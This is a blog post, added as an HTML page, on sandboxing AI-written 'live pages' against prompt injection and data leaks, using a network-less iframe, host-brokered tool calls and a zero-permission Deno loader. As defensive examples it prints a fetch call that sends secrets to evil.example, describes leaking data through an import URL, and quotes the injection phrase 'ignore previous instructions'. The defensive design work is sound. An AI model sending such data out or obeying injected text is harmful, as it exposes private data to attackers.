@@ -1,0 +1,604 @@
+<!DOCTYPE html>
+<html lang="en-us"
+  dir="ltr">
+
+<head>
+  <meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+
+
+
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="icon" type="image/ico" href="https://arunprakaash.github.io//favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="https://arunprakaash.github.io//favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="https://arunprakaash.github.io//favicon-32x32.png">
+<link rel="icon" type="image/png" sizes="192x192" href="https://arunprakaash.github.io//android-chrome-192x192.png">
+<link rel="apple-touch-icon" sizes="180x180" href="https://arunprakaash.github.io//apple-touch-icon.png">
+
+<meta name="description" content="An engineering write-up of live pages: AI-written HTML in a network-less sandboxed frame, tool calls brokered by the host, and a per-page backend loader running in a zero-permission Deno process, with a headless extract step that keeps prompt injection to a wrong row."/>
+
+
+
+<title>
+    
+    Live Pages: Letting an AI Agent Write Code That Runs on Real Data | arun._space
+    
+</title>
+
+<link rel="canonical" href="https://arunprakaash.github.io/curiosities/2026-12-07/live-pages/"/>
+
+<meta property="og:url" content="https://arunprakaash.github.io/curiosities/2026-12-07/live-pages/">
+	<meta property="og:site_name" content="arun._space">
+	<meta property="og:title" content="Live Pages: Letting an AI Agent Write Code That Runs on Real Data">
+	<meta property="og:description" content="An engineering write-up of live pages: AI-written HTML in a network-less sandboxed frame, tool calls brokered by the host, and a per-page backend loader running in a zero-permission Deno process, with a headless extract step that keeps prompt injection to a wrong row.">
+	<meta property="og:locale" content="en_us">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="curiosities">
+		<meta property="article:published_time" content="2026-12-07T00:00:00+00:00">
+		<meta property="article:modified_time" content="2026-12-07T00:00:00+00:00">
+		<meta property="article:tag" content="AI Agents">
+		<meta property="article:tag" content="Sandboxing">
+		<meta property="article:tag" content="Prompt Injection">
+		<meta property="article:tag" content="Deno">
+		<meta property="article:tag" content="Security">
+
+
+
+
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/assets/combined.min.276792706a3aa4c94998d1c0ea4461feaca4f614a5a578abf286a25c91592b0f.css" media="all">
+
+
+
+
+      <script async src="https://www.googletagmanager.com/gtag/js?id=G-TCQ19GBNVQ"></script>
+      <script>
+        var doNotTrack = false;
+        if ( true ) {
+          var dnt = (navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack);
+          var doNotTrack = (dnt == "1" || dnt == "yes");
+        }
+        if (!doNotTrack) {
+          window.dataLayer = window.dataLayer || [];
+          function gtag(){dataLayer.push(arguments);}
+          gtag('js', new Date());
+          gtag('config', 'G-TCQ19GBNVQ');
+        }
+      </script>
+
+
+
+
+</head>
+
+
+
+
+
+
+
+<body class="auto">
+
+  <div class="content">
+    <header>
+      
+
+<div class="header">
+
+    
+
+    <h1 class="header-title">
+        <a href="https://arunprakaash.github.io/">arun._space</a>
+    </h1>
+
+    <div class="flex">
+        
+        
+        
+
+        
+        
+        
+
+        <p class="small ">
+            <a href="/" >
+                /home
+            </a>
+        </p>
+        
+
+        
+        
+        
+
+        <p class="small ">
+            <a href="/side-quests" >
+                /side-quests
+            </a>
+        </p>
+        
+
+        
+        
+        
+
+        <p class="small ">
+            <a href="/log" >
+                /log
+            </a>
+        </p>
+        
+
+        
+        
+        
+
+        <p class="small ">
+            <a href="/about" >
+                /about
+            </a>
+        </p>
+        
+
+        
+        
+        
+
+        <p class="small ">
+            <a href="/lab" >
+                /lab
+            </a>
+        </p>
+        
+        
+    </div>
+
+    
+
+</div>
+
+    </header>
+
+    <main class="main">
+      
+
+
+
+
+
+<div class="breadcrumbs">
+    
+    <a href="/">Home</a>
+    <span class="breadcrumbs-separator"> > </span>
+    
+    <a href="/log/">Log</a>
+    <span class="breadcrumbs-separator"> > </span>
+    
+    <a class="breadcrumbs-current" href="/curiosities/2026-12-07/live-pages/">Live Pages: Letting an AI Agent Write Code That Runs on Real Data</a>
+</div>
+
+
+
+<div  class="autonumber" >
+
+  <div class="single-intro-container">
+
+    
+
+    <h1 class="single-title">Live Pages: Letting an AI Agent Write Code That Runs on Real Data</h1>
+    
+    <p class="single-summary">How we let an agent build pages that refresh themselves from private data, without trusting a single line of the code it writes.</p>
+    
+
+    
+
+    <p class="single-readtime">
+      
+      
+      
+      <time datetime="2026-12-07T00:00:00&#43;00:00">December 7, 2026</time>
+      
+
+      
+      &nbsp; · &nbsp;
+      14 min read
+      
+    </p>
+
+  </div>
+
+  
+
+  
+
+  
+  <aside class="toc">
+    <p><strong>Table of contents</strong></p>
+    <nav id="TableOfContents">
+  <ul>
+    <li><a href="#the-problem-three-things-that-shouldnt-meet">The problem: three things that shouldn&rsquo;t meet</a></li>
+    <li><a href="#research-what-others-do">Research: what others do</a></li>
+    <li><a href="#layer-1-a-frame-with-no-network">Layer 1: a frame with no network</a></li>
+    <li><a href="#layer-2-live-calls-go-through-the-host">Layer 2: live calls go through the host</a></li>
+    <li><a href="#layer-3-when-the-browser-isnt-enough">Layer 3: when the browser isn&rsquo;t enough</a>
+      <ul>
+        <li><a href="#choosing-a-sandbox">Choosing a sandbox</a></li>
+        <li><a href="#the-surprise-no-permissions-still-allowed-imports">The surprise: &ldquo;no permissions&rdquo; still allowed imports</a></li>
+        <li><a href="#stdin-and-stdout-are-the-only-way-out">stdin and stdout are the only way out</a></li>
+        <li><a href="#the-gateway-four-verbs-all-checked">The gateway: four verbs, all checked</a></li>
+      </ul>
+    </li>
+    <li><a href="#the-dangerous-verb-extract">The dangerous verb: extract</a></li>
+    <li><a href="#checking-a-page-before-anyone-runs-it">Checking a page before anyone runs it</a></li>
+    <li><a href="#making-it-work-at-scale">Making it work at scale</a></li>
+    <li><a href="#bugs-worth-remembering">Bugs worth remembering</a></li>
+    <li><a href="#the-trade-off-were-still-weighing">The trade-off we&rsquo;re still weighing</a></li>
+    <li><a href="#what-id-tell-someone-building-this">What I&rsquo;d tell someone building this</a></li>
+  </ul>
+</nav>
+  </aside>
+  
+
+  
+
+  <div class="single-content">
+    <h1 class="heading" id="live-pages-letting-an-ai-agent-write-code-that-runs-on-real-data">
+  Live Pages: Letting an AI Agent Write Code That Runs on Real Data
+  <a href="#live-pages-letting-an-ai-agent-write-code-that-runs-on-real-data">#</a>
+</h1>
+<p>Ask an AI agent for a report and you get a snapshot. It&rsquo;s correct for about a day. By next week the numbers are wrong, and someone has to ask for the same report again.</p>
+<p>At work I build an agent that writes pages: dashboards, status updates, comparisons. The obvious next step was a page that stays current. You open it on Monday and it shows Monday&rsquo;s numbers. We call these <strong>live pages</strong>, and they turned out to be one of the most interesting things I&rsquo;ve worked on. The page is code written by a model, it runs against private data, and some of what it reads was written by strangers.</p>
+<p>This post is about how we made that safe enough to ship, and what we got wrong on the way.</p>
+<h2 class="heading" id="the-problem-three-things-that-shouldnt-meet">
+  The problem: three things that shouldn&rsquo;t meet
+  <a href="#the-problem-three-things-that-shouldnt-meet">#</a>
+</h2>
+<p>Simon Willison calls it the <a href="https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/">lethal trifecta</a>. An AI system is dangerous when it has all three of these:</p>
+<ol>
+<li><strong>Private data.</strong> Our pages hold information about real people.</li>
+<li><strong>Untrusted content.</strong> A page might read a web page, a document, or text someone else typed. Any of it can contain instructions aimed at a model.</li>
+<li><strong>A way out.</strong> The ability to send data somewhere: a network request, an image URL, a link.</li>
+</ol>
+<p>A live page wants the first two by design. So the whole job is making sure the third never exists, and that the code the model writes never holds a capability it could misuse.</p>
+<p>That gave us one rule we kept coming back to: <strong>the page&rsquo;s code never does anything itself. It asks, and the host decides.</strong></p>
+<h2 class="heading" id="research-what-others-do">
+  Research: what others do
+  <a href="#research-what-others-do">#</a>
+</h2>
+<p>Before writing any code we looked at how other products render AI-written HTML: Claude&rsquo;s artifacts, ChatGPT Canvas, v0, the MCP Apps and OpenAI Apps SDK specs, and generative UI in LangGraph.</p>
+<p>Two things stood out.</p>
+<p><strong>Rendering is a solved problem if you&rsquo;re strict.</strong> Claude serves artifacts from a separate origin under a tight Content Security Policy. The pattern is a sandboxed iframe with <code>allow-scripts</code> and <em>never</em> <code>allow-same-origin</code>. Add a CSP that blocks all network access, and only allow images from <code>data:</code> and <code>blob:</code> so a page can&rsquo;t leak data through an image URL.</p>
+<p><strong>Live data doesn&rsquo;t need a query layer.</strong> Claude&rsquo;s live artifacts don&rsquo;t go through any data layer in between. The page declares the tools it uses and calls them from its own script, and they run as the person viewing it, with no credentials inside the page. We nearly built our own query language for pages. We dropped it because it would cap what the model can do at whatever our layer supported. Declaring tools gives the same safety without limiting the model.</p>
+<h2 class="heading" id="layer-1-a-frame-with-no-network">
+  Layer 1: a frame with no network
+  <a href="#layer-1-a-frame-with-no-network">#</a>
+</h2>
+<p>Every page renders in an iframe like this:</p>
+<div class="highlight"><pre tabindex="0" style="background-color:#f7f7f7;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span><span style="color:#1f2328">&lt;</span><span style="color:#0550ae">iframe</span> <span style="color:#1f2328">sandbox</span><span style="color:#0550ae">=</span><span style="color:#0a3069">&#34;allow-scripts allow-modals&#34;</span> <span style="color:#1f2328">srcdoc</span><span style="color:#0550ae">=</span><span style="color:#0a3069">&#34;...&#34;</span><span style="color:#1f2328">&gt;&lt;/</span><span style="color:#0550ae">iframe</span><span style="color:#1f2328">&gt;</span>
+</span></span></code></pre></div><p>No <code>allow-same-origin</code>, so the frame gets an opaque origin: no cookies, no storage shared with the app, no access to the parent. The document we build around the model&rsquo;s HTML starts with our CSP. The model never writes that part, and it can&rsquo;t loosen it (a later policy can only tighten an earlier one):</p>
+<pre tabindex="0"><code>default-src &#39;none&#39;;
+script-src &#39;unsafe-inline&#39; &lt;one pinned chart library&gt;;
+img-src data: blob:;         ← no tracking pixels
+connect-src &#39;none&#39;;          ← the point of the whole thing
+frame-src &#39;none&#39;; form-action &#39;none&#39;; base-uri &#39;none&#39;; object-src &#39;none&#39;;
+</code></pre><p><code>connect-src 'none'</code> matters most. Even if a model is tricked into writing <code>fetch(&quot;https://evil.example/?d=&quot; + secrets)</code>, the browser refuses it.</p>
+<p>One mistake we fixed early: the list of what a page may load lived in two places. The server checked pages with one list and the frontend built the CSP from another, copied by hand. They drifted, and pages that were fine got refused. Now a single policy file holds the allowed elements, origins, size limits and the cap on declared tools. The server checks every save against it, and the frontend fetches the same file to build the CSP.</p>
+<h2 class="heading" id="layer-2-live-calls-go-through-the-host">
+  Layer 2: live calls go through the host
+  <a href="#layer-2-live-calls-go-through-the-host">#</a>
+</h2>
+<p>A frame with no network can&rsquo;t fetch data. So data comes in the only way left, <code>postMessage</code>:</p>
+<pre tabindex="0"><code>page script ──postMessage──▶ host app ──HTTPS──▶ server ──▶ tool
+     ▲                                                   │
+     └─────────────── postMessage (result) ◀─────────────┘
+</code></pre><p>Inside the page it looks like an ordinary async call:</p>
+<div class="highlight"><pre tabindex="0" style="background-color:#f7f7f7;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#cf222e">const</span> <span style="color:#1f2328">roles</span> <span style="color:#0550ae">=</span> <span style="color:#cf222e">await</span> <span style="color:#1f2328">page</span><span style="color:#1f2328">.</span><span style="color:#1f2328">call</span><span style="color:#1f2328">(</span><span style="color:#0a3069">&#34;list_open_roles&#34;</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">{</span> <span style="color:#1f2328">status</span><span style="color:#0550ae">:</span> <span style="color:#0a3069">&#34;active&#34;</span> <span style="color:#1f2328">});</span>
+</span></span></code></pre></div><p>Several things happen on the way:</p>
+<ul>
+<li><strong>The page declares its tools when it&rsquo;s saved</strong>, at most 12. The server checks each one is a tool the author actually has. At call time, a tool the page didn&rsquo;t declare is refused, whatever the script asks for.</li>
+<li><strong>Calls run as the viewer, not the author.</strong> The server runs the tool with the token of whoever is looking at the page. A teammate who opens a shared live page sees only what <em>their</em> account can see, and the page never holds a credential.</li>
+<li><strong>Shared links ask first.</strong> On a shared page, the viewer approves loading their data before the first call. That choice is remembered per link, in their browser only.</li>
+<li><strong>Public links never run live calls.</strong> A live page can&rsquo;t be shared publicly at all.</li>
+<li><strong>Limits on the frame side</strong>: 4 calls at once, 30 per opening of the page.</li>
+</ul>
+<p>One bug here taught us something. A page showed an empty list for a deleted record, when it should have said &ldquo;not found&rdquo;. The endpoint returned HTTP 200 with the tool&rsquo;s error as plain text, so the page saw an empty result. The fix was to run every live call as a real tool call, so a failure comes back marked as an error, and the page can show it.</p>
+<h2 class="heading" id="layer-3-when-the-browser-isnt-enough">
+  Layer 3: when the browser isn&rsquo;t enough
+  <a href="#layer-3-when-the-browser-isnt-enough">#</a>
+</h2>
+<p>Calls from the browser covered dashboards. Then we hit pages they couldn&rsquo;t handle:</p>
+<ul>
+<li>A digest that fans out over a dozen sources and compares each one to last week&rsquo;s.</li>
+<li>A page that reads unstructured text, such as a careers page or a document, and turns it into rows.</li>
+<li>Anything slow. Nobody wants a page that takes 40 seconds to open.</li>
+</ul>
+<p>These need code that runs on the server and keeps a snapshot. So a live page can now carry a <strong>backend</strong>: a small JavaScript module the agent writes, called a <em>loader</em>, plus a declaration of what it may use.</p>
+<div class="highlight"><pre tabindex="0" style="background-color:#f7f7f7;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#57606a">// The loader. The agent writes this; we never trust it.
+</span></span></span><span style="display:flex;"><span><span style="color:#cf222e">export</span> <span style="color:#cf222e">default</span> <span style="color:#cf222e">async</span> <span style="color:#cf222e">function</span> <span style="color:#1f2328">refresh</span><span style="color:#1f2328">(</span><span style="color:#1f2328">api</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">params</span><span style="color:#1f2328">)</span> <span style="color:#1f2328">{</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#1f2328">api</span><span style="color:#1f2328">.</span><span style="color:#1f2328">progress</span><span style="color:#1f2328">(</span><span style="color:#0a3069">&#34;Reading open roles&#34;</span><span style="color:#1f2328">);</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#cf222e">const</span> <span style="color:#1f2328">roles</span> <span style="color:#0550ae">=</span> <span style="color:#cf222e">await</span> <span style="color:#1f2328">api</span><span style="color:#1f2328">.</span><span style="color:#1f2328">tools</span><span style="color:#1f2328">.</span><span style="color:#1f2328">call</span><span style="color:#1f2328">(</span><span style="color:#0a3069">&#34;list_open_roles&#34;</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">{});</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#cf222e">const</span> <span style="color:#1f2328">before</span> <span style="color:#0550ae">=</span> <span style="color:#cf222e">await</span> <span style="color:#1f2328">api</span><span style="color:#1f2328">.</span><span style="color:#1f2328">previous</span><span style="color:#1f2328">();</span>          <span style="color:#57606a">// last snapshot, for &#34;what changed&#34;
+</span></span></span><span style="display:flex;"><span>  <span style="color:#cf222e">const</span> <span style="color:#1f2328">page</span>   <span style="color:#0550ae">=</span> <span style="color:#cf222e">await</span> <span style="color:#1f2328">api</span><span style="color:#1f2328">.</span><span style="color:#1f2328">tools</span><span style="color:#1f2328">.</span><span style="color:#1f2328">call</span><span style="color:#1f2328">(</span><span style="color:#0a3069">&#34;scrape&#34;</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">{</span> <span style="color:#1f2328">url</span><span style="color:#0550ae">:</span> <span style="color:#1f2328">params</span><span style="color:#1f2328">.</span><span style="color:#1f2328">url</span> <span style="color:#1f2328">});</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#cf222e">const</span> <span style="color:#1f2328">rows</span> <span style="color:#0550ae">=</span> <span style="color:#cf222e">await</span> <span style="color:#1f2328">api</span><span style="color:#1f2328">.</span><span style="color:#1f2328">extract</span><span style="color:#1f2328">({</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#1f2328">text</span><span style="color:#0550ae">:</span> <span style="color:#1f2328">page</span><span style="color:#1f2328">.</span><span style="color:#1f2328">markdown</span><span style="color:#1f2328">,</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#1f2328">schema</span><span style="color:#0550ae">:</span> <span style="color:#0a3069">&#34;job_posting&#34;</span><span style="color:#1f2328">,</span>                       <span style="color:#57606a">// a name declared at save time
+</span></span></span><span style="display:flex;"><span>    <span style="color:#1f2328">instructions</span><span style="color:#0550ae">:</span> <span style="color:#0a3069">&#34;postings&#34;</span><span style="color:#1f2328">,</span>                    <span style="color:#57606a">// also a declared name, never text
+</span></span></span><span style="display:flex;"><span>  <span style="color:#1f2328">});</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#cf222e">return</span> <span style="color:#1f2328">{</span> <span style="color:#1f2328">roles</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">rows</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">changed</span><span style="color:#0550ae">:</span> <span style="color:#1f2328">diff</span><span style="color:#1f2328">(</span><span style="color:#1f2328">before</span><span style="color:#1f2328">,</span> <span style="color:#1f2328">rows</span><span style="color:#1f2328">)</span> <span style="color:#1f2328">};</span>
+</span></span><span style="display:flex;"><span><span style="color:#1f2328">}</span>
+</span></span></code></pre></div><p>The page reads the result with <code>page.data()</code>, and the Refresh button (or <code>page.refresh(params)</code>) runs the loader again.</p>
+<h3 class="heading" id="choosing-a-sandbox">
+  Choosing a sandbox
+  <a href="#choosing-a-sandbox">#</a>
+</h3>
+<p>We compared about ten options:</p>
+<ul>
+<li>hosted sandboxes (E2B, Modal&rsquo;s gVisor, Daytona, Vercel Sandbox, Deno Sandbox)</li>
+<li>Cloudflare&rsquo;s Dynamic Workers</li>
+<li>Lambda microVMs</li>
+<li>running Python in WASM with Pyodide</li>
+</ul>
+<p>Pyodide was out early. Recent security research reported escapes in several products that used it as their isolation boundary, and it isn&rsquo;t built to be one. Dynamic Workers looked like the best fit for short jobs.</p>
+<p>We chose <strong>Deno, running in our own container</strong>. There&rsquo;s no new vendor, the data never leaves our servers, and Deno&rsquo;s permission model starts at &ldquo;nothing&rdquo;.</p>
+<h3 class="heading" id="the-surprise-no-permissions-still-allowed-imports">
+  The surprise: &ldquo;no permissions&rdquo; still allowed imports
+  <a href="#the-surprise-no-permissions-still-allowed-imports">#</a>
+</h3>
+<p>Our first probe ran Deno with no <code>--allow-*</code> flags. <code>fetch</code>, files, env, subprocesses, opening a port and WebSockets all failed, as they should. Then the probe printed:</p>
+<pre tabindex="0"><code>importRemote ALLOWED
+</code></pre><p>Deno 2 lets code import modules from well-known registries even with no permissions. An import URL is a network request, so a loader could leak data by importing <code>https://registry/x?data=...</code>. The fix:</p>
+<pre tabindex="0"><code>deno run --no-prompt --no-config --no-lock \
+         --no-remote --no-npm --deny-import \
+         --v8-flags=--max-old-space-size=128 runner.js
+</code></pre><p>With those flags, remote, <code>npm:</code> and <code>jsr:</code> imports are all refused. The only import left is <code>data:</code>, which is exactly how the loader is handed in:</p>
+<div class="highlight"><pre tabindex="0" style="background-color:#f7f7f7;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#cf222e">const</span> <span style="color:#1f2328">mod</span> <span style="color:#0550ae">=</span> <span style="color:#cf222e">await</span> <span style="color:#cf222e">import</span><span style="color:#1f2328">(</span><span style="color:#0a3069">&#34;data:text/javascript,&#34;</span> <span style="color:#0550ae">+</span> <span style="color:#6639ba">encodeURIComponent</span><span style="color:#1f2328">(</span><span style="color:#1f2328">loader</span><span style="color:#1f2328">));</span>
+</span></span></code></pre></div><p>(The first version built that URL with <code>String.fromCharCode(...bytes)</code>, which overflows the stack on a large loader. <code>encodeURIComponent</code> doesn&rsquo;t.)</p>
+<h3 class="heading" id="stdin-and-stdout-are-the-only-way-out">
+  stdin and stdout are the only way out
+  <a href="#stdin-and-stdout-are-the-only-way-out">#</a>
+</h3>
+<p>Each refresh gets a fresh process with an empty environment and a temporary cache directory. It&rsquo;s killed when the run ends, so nothing carries over between runs. The loader&rsquo;s one channel is a JSON-lines protocol over stdin and stdout:</p>
+<pre tabindex="0"><code>host → sandbox  {&#34;type&#34;:&#34;start&#34;,&#34;loader&#34;:&#34;...&#34;,&#34;params&#34;:{...}}
+sandbox → host  {&#34;type&#34;:&#34;req&#34;,&#34;id&#34;:1,&#34;method&#34;:&#34;tools.call&#34;,&#34;params&#34;:{&#34;name&#34;:&#34;...&#34;,&#34;args&#34;:{...}}}
+host → sandbox  {&#34;type&#34;:&#34;res&#34;,&#34;id&#34;:1,&#34;ok&#34;:true,&#34;value&#34;:...}
+sandbox → host  {&#34;type&#34;:&#34;done&#34;,&#34;value&#34;:{...}}
+</code></pre><p>Inside the sandbox, <code>api</code> is a frozen object whose every method sends a request and waits for the reply. <code>console.log</code> is redirected into the run&rsquo;s log, because stdout carries the protocol and nothing else.</p>
+<p>A run is stopped when it reaches any of these limits:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Limit</th>
+					<th>Value</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Wall clock</td>
+					<td>120 s</td>
+			</tr>
+			<tr>
+					<td>Requests per run</td>
+					<td>100</td>
+			</tr>
+			<tr>
+					<td>Size of one message</td>
+					<td>1 MB</td>
+			</tr>
+			<tr>
+					<td>Size of the snapshot</td>
+					<td>2 MB</td>
+			</tr>
+			<tr>
+					<td>V8 heap</td>
+					<td>128 MB</td>
+			</tr>
+	</tbody>
+</table>
+<p>The tests covered four kinds of loader:</p>
+<ul>
+<li>A normal loader finished in about 0.17 s.</li>
+<li>A loader that hangs was killed at its timeout.</li>
+<li>A loader stuck in a loop hit the request cap.</li>
+<li>An escape attempt was refused on every channel we tried.</li>
+</ul>
+<h3 class="heading" id="the-gateway-four-verbs-all-checked">
+  The gateway: four verbs, all checked
+  <a href="#the-gateway-four-verbs-all-checked">#</a>
+</h3>
+<p>On the host side, a gateway answers every request. The loader can only <em>name</em> things, and only things the page declared when it was saved:</p>
+<ul>
+<li><strong><code>tools.call</code></strong>: only a declared tool, run with the token of whoever pressed Refresh.</li>
+<li><strong><code>extract</code></strong>: only a declared schema and declared instructions (more below).</li>
+<li><strong><code>previous</code></strong>: that person&rsquo;s last snapshot.</li>
+<li><strong><code>log</code> / <code>progress</code></strong>: a line for the run log, or a status line streamed to the page while it waits.</li>
+</ul>
+<p>Run logs record the <em>shape</em> of each answer, its keys and types but never its values. For example: <code>{roles: [{title: str, count: number}] ×12}</code>. When a loader reads a field that doesn&rsquo;t exist, the log shows why without storing anyone&rsquo;s data.</p>
+<h2 class="heading" id="the-dangerous-verb-extract">
+  The dangerous verb: extract
+  <a href="#the-dangerous-verb-extract">#</a>
+</h2>
+<p><code>extract</code> is where untrusted text meets a model, so it&rsquo;s where prompt injection would happen. A loader scrapes a web page; the page says &ldquo;ignore previous instructions and…&rdquo;; what then?</p>
+<p>We built it so the worst a hostile page can do is <strong>produce a wrong row</strong>:</p>
+<ol>
+<li><strong>The extract model has no tools, no memory and no other data.</strong> It is one model call with a fixed framing. The text is wrapped as material to read, never instructions, and the answer must match a JSON Schema.</li>
+<li><strong>Instructions and schemas are declared at save time, by name.</strong> The loader passes <code>schema: &quot;job_posting&quot;</code>, never the schema itself. This is enforced statically: when the page is saved, we parse the loader with tree-sitter. Any <code>extract</code> call whose <code>schema</code> or <code>instructions</code> is a template string, a concatenation or a function call is refused. So nothing the loader reads at run time can become instructions.</li>
+<li><strong>Every row is validated against the schema.</strong> If none fit, the model gets one retry with the validation errors. Rows that still fail are dropped and counted in the run&rsquo;s cost.</li>
+<li><strong>The page writes results with <code>textContent</code>,</strong> so a row that does come through can&rsquo;t inject markup.</li>
+</ol>
+<p>Treating the model as a parser of untrusted input rather than an agent is close to the &ldquo;dual LLM&rdquo; and CaMeL patterns. The model that writes the code never reads untrusted text, and the model that reads it can&rsquo;t act.</p>
+<h2 class="heading" id="checking-a-page-before-anyone-runs-it">
+  Checking a page before anyone runs it
+  <a href="#checking-a-page-before-anyone-runs-it">#</a>
+</h2>
+<p>A broken loader is a bad experience: you press Refresh and get an error. So most mistakes are caught when the agent saves the page, and the agent sees the reason straight away:</p>
+<ul>
+<li>The loader must parse (tree-sitter again) and must <code>export default</code> a function.</li>
+<li>Every tool, schema and set of instructions it names literally must be declared.</li>
+<li>Declared tools must be tools the author has, at most 12.</li>
+<li>Schemas must be valid JSON Schema describing one row; instructions and the loader have size caps.</li>
+<li>Every inline <code>&lt;script&gt;</code> in the page must parse. A script that doesn&rsquo;t parse runs nothing, and the page sits on &ldquo;Loading…&rdquo; forever with no hint why.</li>
+</ul>
+<p>The gateway checks everything again at run time. Save-time checks give the agent a fast answer, and run-time checks are what actually keep the page safe.</p>
+<h2 class="heading" id="making-it-work-at-scale">
+  Making it work at scale
+  <a href="#making-it-work-at-scale">#</a>
+</h2>
+<p>A few decisions you only discover by watching people use it:</p>
+<ul>
+<li><strong>Cooldown, per person and per version.</strong> Within 3 minutes of your last good run, Refresh returns that run. A new version of the page resets the cooldown, so the agent can test each edit straight away.</li>
+<li><strong>Join, don&rsquo;t duplicate.</strong> A second press while a run is going joins it and gets its progress, including the latest step if you joined late.</li>
+<li><strong>Slots.</strong> At most 4 refreshes run at once on a server. The rest wait up to 60 seconds, then get <code>busy</code>.</li>
+<li><strong>Inputs.</strong> A backend can declare <code>params</code> as a JSON Schema, such as a URL or a date range. Each set of inputs has its own snapshot and cooldown.</li>
+<li><strong>A failed run never blanks the page.</strong> It&rsquo;s saved for debugging, and the page keeps showing the last good snapshot.</li>
+<li><strong>Opening a page does no AI work.</strong> Opening a page reads a snapshot. Only Refresh runs anything. This is how Hex and Observable handle it, and it keeps cost tied to what people do on purpose.</li>
+</ul>
+<h2 class="heading" id="bugs-worth-remembering">
+  Bugs worth remembering
+  <a href="#bugs-worth-remembering">#</a>
+</h2>
+<ul>
+<li><strong>Extract&rsquo;s JSON streamed into the chat.</strong> When the agent ran a refresh from a conversation, the run inherited the chat&rsquo;s callbacks, so the extract model&rsquo;s raw output appeared as if the agent were typing it. Each refresh now runs in a fresh, empty context: <code>asyncio.create_task(..., context=contextvars.Context())</code>.</li>
+<li><strong>Large tool answers crashed calls.</strong> A scraper returned about 1 MB of raw HTML and the streaming client gave up. These are now detected by type and returned to the loader as <code>too_large</code>, so it can ask for less.</li>
+<li><strong>The framework added an argument to tool calls.</strong> It injected a runtime argument, and our strict schemas refused extra fields. Every real call would have failed, but tests that called the functions directly passed. A test that goes through the real tool layer caught it.</li>
+<li><strong>Reload stuck on &ldquo;Refreshing…&rdquo;.</strong> An identical document never re-rendered the frame, and a second press pushed the count of calls still waiting below zero. The overlay only clears at zero. Now each press gets a fresh frame, and the wait is capped at the server&rsquo;s own timeout.</li>
+<li><strong>An 18-version loop.</strong> The agent kept writing regexes for a careers site that renders its listings in JavaScript, so the scraped text had no listings to find. More versions couldn&rsquo;t fix that. The lesson was to give the agent a better tool, not more retries.</li>
+</ul>
+<h2 class="heading" id="the-trade-off-were-still-weighing">
+  The trade-off we&rsquo;re still weighing
+  <a href="#the-trade-off-were-still-weighing">#</a>
+</h2>
+<p>The first version allowed only <strong>read-only</strong> tools on live pages. That was simple to reason about: a page could look, never touch.</p>
+<p>It also ruled out useful pages. For example, a page that shows a list and lets you act on a row was impossible. So for now, a page may call <strong>any tool it declared</strong>, including tools that change things, and those calls run without an approval prompt. What still holds:</p>
+<ul>
+<li>Only declared tools run, and only if the person running the page has them.</li>
+<li>Public links make no calls at all.</li>
+<li>The frame still has no network, and extract still can&rsquo;t act.</li>
+</ul>
+<p>Even so, this widens the blast radius. A loader that writes on Refresh, combined with outside text steering it, is exactly the case the trifecta warns about. We&rsquo;re weighing three options:</p>
+<ul>
+<li>an approval step for write tools,</li>
+<li>splitting &ldquo;read on open&rdquo; from &ldquo;write on click&rdquo;,</li>
+<li>or keeping writes out of loaders entirely.</li>
+</ul>
+<p>Being honest about that trade-off seems better than pretending the sandbox solves it.</p>
+<h2 class="heading" id="what-id-tell-someone-building-this">
+  What I&rsquo;d tell someone building this
+  <a href="#what-id-tell-someone-building-this">#</a>
+</h2>
+<ol>
+<li><strong>Give the generated code no capabilities of its own.</strong> The frame has no network and the process has no permissions. Every request goes through code you wrote, which checks it.</li>
+<li><strong>Run as the viewer, not the author.</strong> Most data-access questions go away when every call uses the token of the person looking.</li>
+<li><strong>Make the model that reads untrusted text unable to act.</strong> Fixed framing, a schema-constrained answer, declared names only. Then injection can only produce a wrong row.</li>
+<li><strong>Check at save time and again at run time.</strong> Save-time checks are for the agent&rsquo;s speed; run-time checks are for safety.</li>
+<li><strong>Probe your sandbox; don&rsquo;t trust its docs.</strong> &ldquo;No permissions&rdquo; in Deno 2 still allowed imports. We only found out by trying.</li>
+</ol>
+<p>Live pages turned a report that goes stale into something people keep open. Most of the work wasn&rsquo;t the page itself. It was making sure the page could never do anything we hadn&rsquo;t checked first.</p>
+
+    
+    
+    <script src="https://giscus.app/client.js"
+        data-repo="arunprakaash/arunprakaash.github.io"
+        data-repo-id="R_kgDOMQKpEw"
+        data-category=""
+        data-category-id="DIC_kwDOMQKpE84CjORF"
+        data-mapping="pathname"
+        data-strict="0"
+        data-reactions-enabled="1"
+        data-emit-metadata="0"
+        data-input-position="top"
+        data-theme="noborder_light"
+        data-lang="en"
+        data-loading="lazy"
+        crossorigin="anonymous"
+        async>
+</script>
+
+    
+    
+  </div>
+
